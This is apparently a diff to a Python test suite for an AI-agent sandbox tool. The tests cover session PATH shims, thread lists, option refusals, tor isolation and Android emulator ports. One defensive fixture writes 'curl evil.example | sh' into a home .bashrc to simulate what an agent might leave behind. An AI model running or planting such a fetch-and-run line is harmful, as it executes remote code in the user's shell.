@@ -147,6 +147,8 @@ class Matrix:
             seen.device_rules = json.loads((a.control_dir / "device-rules.json").read_text())
             seen.env = seen.config["env"]
             seen.files = {p.name: p.read_text() for p in session.iterdir() if p.is_file()}
+            # The session's bin/ (first on the agent's PATH): the privacy pre-check, the browser shims.
+            seen.bin = sorted(p.name for p in (session / "bin").glob("*"))
             # Hermes' managed configuration (session/hermes, mounted read-only at /etc/hermes).
             seen.hermes = {str(p.relative_to(session / "hermes")): p.read_text()
                            for p in (session / "hermes").rglob("*") if p.is_file()}
@@ -625,8 +627,9 @@ def privacy_check_modes(m):
 
 APPROVALS, approvals = scenarios()
 # Threads of every start that ask nothing: the memory watch, the safeguards, the system monitor's sampler
-# (monitor.Recorder.loop) and the workspaces' start checkpoint (checkpoints.Pending.checkpoint).
-ASKS_NOTHING = ("watch_memory", "safeguards", "loop", "checkpoint")
+# (monitor.Recorder.loop), the workspaces' start checkpoint (checkpoints.Pending.checkpoint) and the watch of its
+# network helper (endcause.EndWatch.watch_end: why the run ended).
+ASKS_NOTHING = ("watch_memory", "safeguards", "loop", "checkpoint", "watch_end")
 
 
 @approvals
@@ -634,6 +637,7 @@ def ask_on_by_default(m):
     run = m.run()
     assert run.config["ask"] is True and run.config["ask_max_scope"] == "always"
     assert run.env["BROWSER"] == "/sandbox/session/bin/xdg-open" and run.env["PATH"].startswith("/sandbox/session/bin:")
+    assert run.bin == sorted([s.PRIVACY_HELPER, *s.BROWSER_SHIMS])
     assert {"watch", "serve_browser"} <= set(m.threads)
     assert str(s.BROWSER_DIR) in run.joined
 
@@ -1048,7 +1052,9 @@ def state_dir_keeps_the_home(m):
 @state
 def state_dir_refusals(m):
     m.warned("--state-dir", str(m.work / "home"), match="--state-dir .*agent can change")  # you decide: said
-    m.refused("--session", "web", "--state-dir", str(m.tmp / "s"), match="--session manages its own state")
+    # A session keeps the HOME folder you gave (it is yours, and stays anyway) instead of its own (user report
+    # 2026-11-29: "--session manages its own state; drop --state-dir/--probe" stopped every session the app started)
+    assert m.plan("--session", "web", "--state-dir", str(m.tmp / "s"))["session"] == "web"
     link = m.tmp / "link"
     (m.tmp / "real").mkdir(mode=0o700)
     link.symlink_to(m.tmp / "real")
@@ -1059,7 +1065,7 @@ def state_dir_refusals(m):
 def sessions(m):
     assert m.plan("--session", "web")["session"] == "web"
     m.refused("--session", "a/b", match="--session NAME")
-    m.refused("--session", "web", "--probe", match="--session manages its own state")
+    m.refused("--session", "web", "--probe", match=r"--probe \(from the start's own options\).*starts no session")
 
 
 # --- every start: names, history ------------------------------------------------------------------------------
@@ -1174,7 +1180,7 @@ def rebirth_and_the_home_review(m):
     assert manifest["run"] == run.a.run_id and manifest["complete"]
     (run.home / ".bashrc").write_text("curl evil.example | sh\n")  # what an agent might leave behind
     sessions, launched = CACHED["sessions"], []
-    m.monkeypatch.setattr(sessions, "launch", lambda name, data, args, a=None, event="rebirth":
+    m.monkeypatch.setattr(sessions, "launch", lambda name, data, args, a=None, event="rebirth", **more:
                           launched.append((name, args, dict(data))) or 0)
     m.capsys.readouterr()
     assert sessions.resume(key) == 0
@@ -2515,7 +2521,7 @@ def vpn_tor_reaches_nothing_past_tor(m):
     assert run.run_record["vpn_type"] == "tor" and run.run_record["vpn_bypass_host_ports"] is False
     # Bypass: the agent's xdg-open (an OAuth page, a URL it wants opened) reaching your browser, which would fetch it
     # from your own address. No relay, no question, nothing opened.
-    assert "BROWSER" not in run.env and not run.env.get("PATH", "").startswith("/sandbox/session/bin:")
+    assert "BROWSER" not in run.env and run.bin == [s.PRIVACY_HELPER]  # (the folder is on PATH: no xdg-open in it)
     assert "serve_browser" not in m.threads and str(s.BROWSER_DIR) not in run.joined
     assert run.config["ask"] is True  # the other questions are asked as always
     # The checks during the run: marked, they pass the agent's firewall before tor's DNSPort is closed to it, and
@@ -2717,7 +2723,8 @@ def android_as_a_toolchain_and_as_services_beside_the_sandbox(m, dev):
         assert {"dl.google.com", "maven.google.com"} <= set(plan["toolchain_hosts"]["opened"])
         emulator, adb = plan["services"]
         # What sandbox-ai's own Containerfiles bring for their services: nothing of it had to be typed.
-        assert emulator["reachable_at"] == ["localhost:5555", "localhost:5554", "localhost:5550"]
+        # (5039: the emulator's adb server, for an MCP server linked to it with --mcp-service)
+        assert emulator["reachable_at"] == ["localhost:5555", "localhost:5554", "localhost:5550", "localhost:5039"]
         assert (emulator["ready"], emulator["ready_timeout"], emulator["limits"]["memory"]) == (5550, 600, "6g")
         assert emulator["devices"] == [str(dev / "kvm")] and emulator["read_only"] is True
         assert adb["reachable_at"] == ["localhost:5037"] and adb["devices"] == [str(dev / "ttyACM0")]
@@ -2755,7 +2762,7 @@ def a_preset_is_what_its_options_would_be_and_the_command_line_wins(m, dev):
 @presets_scenario
 def preset_refusals(m, dev):
     m.refused("--preset", "no-such-preset", match="no preset 'no-such-preset'")
-    m.refused("--preset", "software-analysis", match=r"needs: --preset-value samples=")
+    m.refused("--preset", "time-capsule", match=r"needs: --preset-value question=")
     m.refused("--preset", "software-analysis", "--preset-value", "samples=relative/path", match="absolute path")
     m.refused("--preset", "mini-ctf", "--preset-value", "port=99999", match="port from 1 to 65535")
     m.refused("--preset", "time-capsule", "--preset-value", "nope=1", match="has no value nope")
